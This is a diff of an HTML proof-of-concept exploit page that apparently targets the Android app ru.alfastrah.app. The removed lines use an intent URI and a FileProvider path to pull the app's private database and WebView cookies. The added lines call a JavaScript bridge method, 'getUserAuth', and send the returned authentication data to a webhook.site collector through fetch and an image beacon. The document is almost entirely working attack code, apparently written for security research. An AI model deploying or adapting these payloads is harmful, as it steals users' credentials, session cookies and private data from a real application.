@@ -1,27 +1,11 @@
-<html>
-<body>
-<pre id="out">Loading 3...</pre>
-<script>                                                                                                                                                                                                                                                
-  function exfilFile(contentUri, filename) {                                                                                                              
-    var iframe = document.createElement('iframe');                                                                                                        
-    iframe.style.display = 'none';                                                                                                                        
-    iframe.src = "intent:#Intent;action=android.intent.action.VIEW;data=" +                                                                               
-      encodeURIComponent(contentUri) +                                                                                                                    
-      ";type=application/octet-stream;launchFlags=0x1;package=com.android.chrome;end";                                                                    
-    document.body.appendChild(iframe);
-  }                                                                                                                                                       
-                                                                                                                                  
-  exfilFile(
-    "content://ru.alfastrah.app.easyphotopicker.fileprovider/root/data/data/ru.alfastrah.app/databases/alfa_db",                                          
-    "alfa_db"     
-  );                                                                                                                                                      
-                                                                                                                                               
-  setTimeout(function() {
-    exfilFile(                                                                                                                                            
-      "content://ru.alfastrah.app.easyphotopicker.fileprovider/root/data/data/ru.alfastrah.app/app_webview/Default/Cookies",
-      "cookies"                                                                                                                                           
-    );
-  }, 1000);                                                                                                                                               
-</script>       
-</body>
-</html>
+<!doctype html>
+<meta charset="utf-8">
+<script>
+const COLLECT = 'https://webhook.site/3b5db16b-a912-432f-b131-ee4d61a2323c/t';
+
+function cb(x) {
+  fetch(COLLECT + '?d=' + encodeURIComponent(JSON.stringify(x)), { mode: 'no-cors' });
+  new Image().src = COLLECT + '?img=' + encodeURIComponent(JSON.stringify(x));
+}
+_dsbridge.call('getUserAuth', JSON.stringify({ data: null, _dscbstub: 'cb' }));
+</script>
